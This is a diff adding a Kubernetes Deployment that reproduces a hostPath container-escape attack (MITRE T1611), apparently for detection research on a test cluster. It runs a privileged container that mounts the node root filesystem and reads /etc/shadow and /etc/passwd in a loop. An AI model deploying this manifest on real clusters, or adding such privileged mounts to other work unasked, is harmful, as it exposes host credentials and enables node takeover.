@@ -1,0 +1,63 @@
+# Attack scenario 1: Container breakout via hostPath volume mount
+# MITRE ATT&CK: T1611 (Escape to Host) | CVE-2024-21626 class
+#
+# This is a Deployment-backed equivalent of Stratus Red Team's
+# k8s.privilege-escalation.hostpath-volume technique. It is used instead of
+# the bare Stratus pod because the research cluster runs on spot instances:
+# bare pods do not survive node interruptions, which repeatedly invalidated
+# timed detection measurements. A Deployment's ReplicaSet reschedules the
+# pod automatically, keeping the malicious workload alive long enough for
+# (a) the EKS audit event to register and (b) detection/dwell-time to be
+# measured reliably.
+#
+# The pod: privileged, mounts the node root filesystem at /host, and
+# continuously reads a sensitive host file so the behaviour is sustained,
+# not a one-shot action that a polling-based detector could miss.
+
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: hostpath-escape-attack
+  namespace: vulnerable
+  labels:
+    attack: hostpath-escape
+    mitre-technique: T1611
+spec:
+  replicas: 1
+  selector:
+    matchLabels:
+      attack: hostpath-escape
+  template:
+    metadata:
+      labels:
+        attack: hostpath-escape
+        mitre-technique: T1611
+    spec:
+      containers:
+        - name: attacker
+          image: busybox:1.36
+          securityContext:
+            privileged: true          # the escalation primitive
+          command: ["/bin/sh", "-c"]
+          args:
+            - |
+              while true; do
+                cat /host/etc/shadow > /dev/null 2>&1
+                cat /host/etc/passwd > /dev/null 2>&1
+                sleep 15
+              done
+          volumeMounts:
+            - name: host-root
+              mountPath: /host          # node root filesystem exposed inside the container
+          resources:
+            requests:
+              cpu: 20m
+              memory: 32Mi
+            limits:
+              cpu: 50m
+              memory: 64Mi
+      volumes:
+        - name: host-root
+          hostPath:
+            path: /                     # the hostPath escape vector
+            type: Directory
